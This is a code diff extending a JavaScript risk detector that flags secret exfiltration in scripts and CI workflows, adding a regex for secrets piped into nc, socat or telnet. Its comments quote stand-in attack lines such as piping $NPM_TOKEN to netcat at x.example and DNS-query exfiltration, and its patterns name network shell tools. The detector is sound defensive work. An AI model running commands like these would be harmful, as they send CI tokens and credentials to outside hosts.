@@ -233,6 +233,8 @@ const UNSUPPORTED_TEXT = {
     // in a CI pipeline it is how a deploy logs in, so it is only named (secret_to_network).
     secretSent: remembered(gated(CI_SECRET_TEXT, new RegExp(String.raw`\b(curl|wget)\b${CMD}${CI_SECRET}`))),
     secretSentByScript: remembered(gated(SECRET_VAR, new RegExp(String.raw`\b(curl|wget)\b${CMD}${SECRET_VAR.source}`))),
+    // A secret piped into a raw socket: echo $NPM_TOKEN | nc x.example 80. Nothing logs in that way.
+    secretToSocket: remembered(gated(CI_SECRET_TEXT, new RegExp(String.raw`${CI_SECRET}${CMD}${PIPE}(nc|ncat|netcat|socat|telnet)\b`))),
     // Every secret of the workflow at once: ${{ toJSON(secrets) }}.
     secretsDump: /\btojson\(\s*secrets\s*\)|\$\{\{\s*secrets\s*\}\}/,
     // A secret in a DNS query name: nslookup $TOKEN.x.example, dig ${{ secrets.NPM_TOKEN }}.x.example.
@@ -274,7 +276,7 @@ function languageTextRisk(language, lower, ci = false) {
         const t = UNSUPPORTED_TEXT;
         lower = joinLines(lower);
         if (t.pipeToShell.test(lower) || t.reverseShell.test(lower) || t.envExfiltration.test(lower)
-            || (!ci && t.secretSentByScript.test(lower)) || t.secretsDump.test(lower) || t.dnsExfiltration.test(lower)
+            || (!ci && t.secretSentByScript.test(lower)) || t.secretToSocket.test(lower) || t.secretsDump.test(lower) || t.dnsExfiltration.test(lower)
             || t.credentialExfiltration.test(lower) || (ci ? t.ciProcessSpawn : t.processSpawn).test(lower)) return "critical";
         // A CI runner is thrown away after the job: rm -rf of a build folder, chmod +x or
         // writing ~/.ssh there is cleanup or setup, not damage that lasts.
@@ -436,7 +438,7 @@ const LANGUAGE_FORBIDDEN_TEXT = {
     unknown: [
         ["pipe_to_shell", UNSUPPORTED_TEXT.pipeToShell],
         ["reverse_shell", UNSUPPORTED_TEXT.reverseShell],
-        ["env_exfiltration", { test: (s, ci) => UNSUPPORTED_TEXT.envExfiltration.test(s) || (!ci && UNSUPPORTED_TEXT.secretSentByScript.test(s)) }],
+        ["env_exfiltration", { test: (s, ci) => UNSUPPORTED_TEXT.envExfiltration.test(s) || UNSUPPORTED_TEXT.secretToSocket.test(s) || (!ci && UNSUPPORTED_TEXT.secretSentByScript.test(s)) }],
         ["secrets_dump", UNSUPPORTED_TEXT.secretsDump],
         ["dns_exfiltration", UNSUPPORTED_TEXT.dnsExfiltration],
         ["credential_exfiltration", UNSUPPORTED_TEXT.credentialExfiltration],
